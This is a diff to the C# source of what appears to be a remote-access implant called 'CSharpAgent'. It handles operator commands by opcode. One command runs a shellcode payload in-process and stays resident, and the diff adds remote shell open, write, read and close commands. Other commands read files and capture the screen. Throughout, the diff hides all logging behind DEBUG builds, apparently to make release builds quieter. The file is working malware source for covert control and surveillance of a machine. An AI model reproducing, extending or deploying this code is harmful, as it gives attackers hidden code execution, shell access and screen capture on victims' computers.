@@ -11,7 +11,9 @@ namespace CSharpAgent
             if (command.Length == 0) return Reply(2, 0);
             if (command[0] == 10)
             {
+#if DEBUG
                 Logger.Error("[exit] cmd 0x0A - operator Exit, Environment.Exit(0) kills this process now");
+#endif
                 Environment.Exit(0);
                 return null; // unreachable - Exit never returns
             }
@@ -22,7 +24,9 @@ namespace CSharpAgent
                     var binLen = command.Length >= 9 ? (int)BinaryReader.ReadU32(command, 5) : 0;
                     if (binLen <= 0 || binLen > command.Length - 9)
                     {
+#if DEBUG
                         Logger.Error("[exit] 0x0C - bad or missing payload length, replying status 1 (nothing to inject)");
+#endif
                         return Reply(1, corrId); // no/short payload => nothing to inject
                     }
                     var payload = new byte[binLen];
@@ -41,16 +45,62 @@ namespace CSharpAgent
                         start = nl + 1;
                     }
 
+#if DEBUG
                     Logger.Info("[0x0C] inject - payload {0} bytes taken from the command, calling ShellcodeRunner.RunPayload", payload.Length);
+#endif
                     ShellcodeRunner.RunPayload(payload);
 
+#if DEBUG
                     Logger.Info("[0x0C] done - PIC agent injected into this process, staying resident, replying status 0");
+#endif
                     return Reply(0, corrId);
                 }
 #if DEBUG
                 catch (Exception ex)
                 {
                     Logger.Error("[exit] 0x0C failed {0}", ex.Message);
+                    return Reply(1, corrId);
+                }
+#else
+                catch (Exception)
+                {
+                    return Reply(1, corrId);
+                }
+#endif
+            }
+            if (command[0] == 1 || command[0] == 2 || command[0] == 3 || command[0] == 4)
+            {
+                try
+                {
+                    byte[] body;
+                    if (command[0] == 1)
+                    {
+                        body = ShellCommands.Open();
+                    }
+                    else
+                    {
+                        if (command.Length < 5 + 8)
+                        {
+#if DEBUG
+                            Logger.Error("[shell] 0x0{0} - missing shell id, replying status 1", command[0]);
+#endif
+                            return Reply(1, corrId);
+                        }
+                        var shellId = BinaryReader.ReadU64(command, 5);
+                        if (command[0] == 2)
+                            body = ShellCommands.Write(shellId, command, 5 + 8, command.Length - 5 - 8);
+                        else if (command[0] == 3)
+                            body = ShellCommands.Read(shellId);
+                        else
+                            body = ShellCommands.Close(shellId);
+                    }
+                    return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
+                }
+
+#if DEBUG
+                catch (Exception ex)
+                {
+                    Logger.Error("[exit] shell 0x0{0} threw {1}", command[0], ex.Message);
                     return Reply(1, corrId);
                 }
 #else
@@ -86,18 +136,25 @@ namespace CSharpAgent
                                 BinaryReader.ReadU64(command, 5 + 8),
                                 BinaryReader.ReadU64(command, 5));
                     }
+#if DEBUG
                     if (body == null)
                         Logger.Error("[fs] 0x0{0} filesystem operation failed - replying status 1 (path/open/read/encode failure; see Fs.cs)", command[0]);
+#endif
                     return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
                 }
 
+#if DEBUG
                 catch (Exception ex)
                 {
-#if DEBUG
                     Logger.Error("[exit] fs 0x0{0} threw {1}", command[0], ex.Message);
-#endif
                     return Reply(1, corrId);
                 }
+#else
+                catch (Exception)
+                {
+                    return Reply(1, corrId);
+                }
+#endif
             }
             if (command[0] == 8 || command[0] == 9)
             {
@@ -108,18 +165,25 @@ namespace CSharpAgent
                         body = ScreenCommands.GetDisplays();
                     else
                         body = ScreenCommands.GetScreenshot(command);
+#if DEBUG
                     if (body == null)
                         Logger.Error("[screen] 0x0{0} screen operation failed - replying status 1 (enumerate/capture/encode failure)", command[0]);
+#endif
                     return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
                 }
 
+#if DEBUG
                 catch (Exception ex)
                 {
-#if DEBUG
                     Logger.Error("[exit] screen 0x0{0} threw {1}", command[0], ex.Message);
-#endif
                     return Reply(1, corrId);
                 }
+#else
+                catch (Exception)
+                {
+                    return Reply(1, corrId);
+                }
+#endif
             }
             return Reply(2, corrId);
         }
@@ -197,7 +261,9 @@ namespace CSharpAgent
 
         private static uint Refuse(uint cause, out byte[] body)
         {
+#if DEBUG
             Logger.Error("[fs] 0x05 ListDirectory refused - replying status 1 with cause {0}", cause);
+#endif
             body = new byte[4];
             BinaryWriter.WriteU32(body, 0, cause);
             return 1;
@@ -435,6 +501,92 @@ namespace CSharpAgent
         }
     }
 
+    internal static class ShellCommands
+    {
+        private const int ReadBufferSize = 4096;
+
+        internal static byte[] Open()
+        {
+            ulong shellId;
+            if (!ShellManager.Default.Open(out shellId))
+            {
+#if DEBUG
+                Logger.Error("[shell] 0x01 OpenShell - spawn failed or no free slot of {0}", ShellManager.MaxStreams);
+#endif
+                return null;
+            }
+#if DEBUG
+            Logger.Info("[shell] 0x01 OpenShell - shell opened, assigned id {0}", shellId);
+#endif
+            var body = new byte[8];
+            BinaryWriter.WriteU64(body, 0, shellId);
+            return body;
+        }
+
+        internal static byte[] Write(ulong shellId, byte[] command, int offset, int count)
+        {
+            var shell = ShellManager.Default.Get(shellId);
+            if (shell == null)
+            {
+#if DEBUG
+                Logger.Error("[shell] 0x02 WriteShell - no open shell for id {0}", shellId);
+#endif
+                return null;
+            }
+
+            while (count > 0 && command[offset + count - 1] == 0)
+                count--;
+
+            var written = shell.Write(command, offset, count);
+            if (written < 0)
+            {
+#if DEBUG
+                Logger.Error("[shell] 0x02 WriteShell - write to shell {0} failed", shellId);
+#endif
+                return null;
+            }
+#if DEBUG
+            Logger.Info("[shell] 0x02 WriteShell - {0} bytes written to shell {1}", written, shellId);
+#endif
+            return new byte[0];
+        }
+
+        internal static byte[] Read(ulong shellId)
+        {
+            var shell = ShellManager.Default.Get(shellId);
+            if (shell == null)
+            {
+#if DEBUG
+                Logger.Error("[shell] 0x03 ReadShell - no open shell for id {0}", shellId);
+#endif
+                return null;
+            }
+
+            var buffer = new byte[ReadBufferSize];
+            var read = shell.Read(buffer, ReadBufferSize);
+            if (read < 0)
+            {
+#if DEBUG
+                Logger.Error("[shell] 0x03 ReadShell - read from shell {0} failed", shellId);
+#endif
+                return null;
+            }
+
+            var body = new byte[read + 1];
+            Array.Copy(buffer, 0, body, 0, read);
+            return body;
+        }
+
+        internal static byte[] Close(ulong shellId)
+        {
+            ShellManager.Default.Close(shellId);
+#if DEBUG
+            Logger.Info("[shell] 0x04 CloseShell - shell closed for id {0}", shellId);
+#endif
+            return new byte[0];
+        }
+    }
+
     internal static class ScreenCommands
     {
         private const uint CaptureDepthQualityThreshold = 60;
@@ -456,7 +608,9 @@ namespace CSharpAgent
             var devices = Screen.GetDevices();
             if (devices == null)
             {
+#if DEBUG
                 Logger.Error("[screen] 0x08 - display enumeration failed");
+#endif
                 return null;
             }
             _devices = devices;
@@ -473,7 +627,9 @@ namespace CSharpAgent
                 BinaryWriter.WriteU32(body, offset + 16, (uint)devices[i].Primary);
                 offset += 20;
             }
+#if DEBUG
             Logger.Info("[screen] 0x08 GetDisplays: {0} display(s)", devices.Length);
+#endif
             return body;
         }
 
@@ -484,23 +640,29 @@ namespace CSharpAgent
             var displayIndex = BinaryReader.ReadU32(command, 5);
             uint quality = BinaryReader.ReadU32(command, 9);
             var isFullScreen = BinaryReader.ReadU32(command, 13);
+#if DEBUG
             Logger.Debug("[screen] 0x09 GetScreenshot display {0} quality {1} full {2}",
                 displayIndex, quality, isFullScreen);
+#endif
 
             if (_devices == null || _devices.Length == 0)
             {
                 _devices = Screen.GetDevices();
                 if (_devices == null)
                 {
+#if DEBUG
                     Logger.Error("[screen] 0x09 - display enumeration failed");
+#endif
                     return null;
                 }
             }
 
             if (displayIndex >= (uint)_devices.Length)
             {
+#if DEBUG
                 Logger.Error("[screen] 0x09 - display index {0} out of range ({1} displays)",
                     displayIndex, _devices.Length);
+#endif
                 return null;
             }
 
@@ -520,7 +682,9 @@ namespace CSharpAgent
 
             if (!graphics.IsInitialized())
             {
+#if DEBUG
                 Logger.Error("[screen] 0x09 - screenshot buffers unavailable for display {0}", displayIndex);
+#endif
                 return null;
             }
 
@@ -550,7 +714,9 @@ namespace CSharpAgent
             if (!Screen.Capture(device, graphics.CurrentScreenshot, graphics.CaptureState,
                     captureOptions, captureStatus))
             {
+#if DEBUG
                 Logger.Error("[screen] 0x09 - capture failed for display {0}", displayIndex);
+#endif
                 graphics.LastFrameClean = false;
                 return null;
             }
@@ -574,7 +740,9 @@ namespace CSharpAgent
                     graphics.CurrentScreenshot, 0, (int)device.Width);
                 if (!encoded || graphics.JpegBuffer.AllocationFailed)
                 {
+#if DEBUG
                     Logger.Error("[screen] 0x09 - full-frame encode failed for display {0}", displayIndex);
+#endif
                     return null;
                 }
 
@@ -636,7 +804,9 @@ namespace CSharpAgent
                     (int)device.Width);
                 if (!encoded || encodeFailed)
                 {
+#if DEBUG
                     Logger.Error("[screen] 0x09 - rect encode failed for display {0}", displayIndex);
+#endif
                     return null;
                 }
 
